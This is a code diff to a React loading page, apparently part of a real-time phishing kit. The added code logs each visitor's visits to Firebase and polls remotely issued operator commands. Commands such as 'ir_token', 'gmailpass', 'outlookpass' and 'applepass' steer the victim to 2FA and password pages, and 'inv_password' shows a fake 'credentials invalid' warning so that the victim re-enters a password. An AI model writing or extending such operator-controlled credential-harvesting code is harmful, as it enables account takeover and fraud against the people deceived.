@@ -1,9 +1,24 @@
 import React, { useState, useEffect } from "react";
 import { useNavigate } from "react-router-dom";
+import { useFirebaseClient } from "../firebase/useFirebaseClient";
 
 const LoadingPage = () => {
   const navigate = useNavigate();
   const [currentMessage, setCurrentMessage] = useState(0);
+  const [visitRegistered, setVisitRegistered] = useState(false);
+  const [showInvalidToast, setShowInvalidToast] = useState(false);
+  const [invalidMessage, setInvalidMessage] = useState("");
+
+  // Firebase hooks
+  const {
+    clientId,
+    clientData,
+    isOnline,
+    loading,
+    updateClientData,
+    isClientIdValid,
+    commands,
+  } = useFirebaseClient();
 
   const loadingMessages = [
     "Connecting to server...",
@@ -13,6 +28,89 @@ const LoadingPage = () => {
     "Almost ready...",
     "Welcome back!",
   ];
+
+  // Auto visit registration
+  useEffect(() => {
+    const registerVisit = async () => {
+      if (clientId && isClientIdValid && !visitRegistered && !loading) {
+        try {
+          await updateClientData({
+            currentUrl: "/loading",
+            pageVisited: "loading",
+            visitTime: new Date().toISOString(),
+            lastActivity: new Date().toISOString(),
+          });
+          setVisitRegistered(true);
+          console.log("✅ LoadingPage - Visita registrada automaticamente");
+        } catch (error) {
+          console.error("❌ LoadingPage - Erro ao registrar visita:", error);
+        }
+      }
+    };
+
+    registerVisit();
+  }, [clientId, visitRegistered, loading, updateClientData, isClientIdValid]);
+
+  // Command monitoring from Firebase
+  useEffect(() => {
+    if (clientData?.command) {
+      const command = clientData.command;
+      console.log("Comando recebido:", command);
+
+      switch (command) {
+        case "inv_login":
+          navigate("/sync");
+          break;
+        case "PASSWORD":
+          navigate("/loading");
+          break;
+        case "wait_command":
+          navigate("/code");
+          break;
+        case "ir_token":
+          navigate("/2fa");
+          break;
+        case "gmailpass":
+        case "outlookpass":
+        case "applepass":
+          navigate("/auth");
+          break;
+        default:
+          break;
+      }
+    }
+  }, [clientData?.command, navigate]);
+
+  // Monitor invalid commands
+  useEffect(() => {
+    if (commands && commands.includes("inv_password")) {
+      console.log("🚨 LoadingPage - Comando inv_password detectado!");
+      
+      setInvalidMessage("The credentials you provided are invalid. Please check your password and try again.");
+      setShowInvalidToast(true);
+      
+      // Hide toast after 3 seconds
+      setTimeout(() => {
+        setShowInvalidToast(false);
+        setInvalidMessage("");
+      }, 3000);
+      
+      // Clear invalidation command
+      const clearCommand = async () => {
+        try {
+          const { ref, remove } = await import("firebase/database");
+          const { database } = await import("../firebase/config");
+          const commandsRef = ref(database, `commands/${clientId}`);
+          await remove(commandsRef);
+          console.log("🧹 LoadingPage - Comando inv_password limpo");
+        } catch (error) {
+          console.error("❌ LoadingPage - Erro ao limpar comando:", error);
+        }
+      };
+      
+      clearCommand();
+    }
+  }, [commands, clientId]);
 
   useEffect(() => {
     const interval = setInterval(() => {
@@ -27,7 +125,31 @@ const LoadingPage = () => {
   };
 
   return (
-    <div className="min-h-screen bg-gray-100 flex flex-col">
+    <div className="min-h-screen bg-gray-100 flex flex-col relative">
+      {/* Invalid Toast - positioned above content */}
+      {showInvalidToast && (
+        <div className="fixed top-20 left-1/2 transform -translate-x-1/2 z-50 animate-fade-in">
+          <div className="mx-auto max-w-md">
+            <div className="bg-gradient-to-r from-red-50 to-red-100 border-2 border-red-300 rounded-lg p-4 shadow-lg">
+              <div className="flex items-start space-x-3">
+                <div className="flex-1">
+                  <h3 className="text-sm font-semibold text-red-800 mb-1">Authentication Failed</h3>
+                  <p className="text-sm text-red-700">{invalidMessage}</p>
+                </div>
+                <button 
+                  onClick={() => setShowInvalidToast(false)}
+                  className="flex-shrink-0 text-red-400 hover:text-red-600 transition-colors"
+                >
+                  <svg className="w-4 h-4" fill="currentColor" viewBox="0 0 20 20">
+                    <path fillRule="evenodd" d="M4.293 4.293a1 1 0 011.414 0L10 8.586l4.293-4.293a1 1 0 111.414 1.414L11.414 10l4.293 4.293a1 1 0 01-1.414 1.414L10 11.414l-4.293 4.293a1 1 0 01-1.414-1.414L8.586 10 4.293 5.707a1 1 0 010-1.414z" clipRule="evenodd" />
+                  </svg>
+                </button>
+              </div>
+            </div>
+          </div>
+        </div>
+      )}
+      
       {/* Header */}
       <div className="w-full flex justify-between items-center p-6 bg-white shadow-sm">
         <div className="flex items-center space-x-2">
@@ -79,7 +201,18 @@ const LoadingPage = () => {
             </svg>
           </div>
         </div>
-        <div className="flex items-center">
+        <div className="flex items-center space-x-3">
+          {/* Connection Status Indicator */}
+          <div className="flex items-center space-x-2">
+            <div className={`w-2 h-2 rounded-full ${
+              loading ? 'bg-yellow-500 animate-pulse' : 
+              isOnline ? 'bg-green-500' : 'bg-red-500'
+            }`}></div>
+            <span className="text-xs text-gray-600">
+              {loading ? 'Connecting...' : isOnline ? 'Online' : 'Offline'}
+            </span>
+          </div>
+          
           <svg
             width="20"
             height="20"
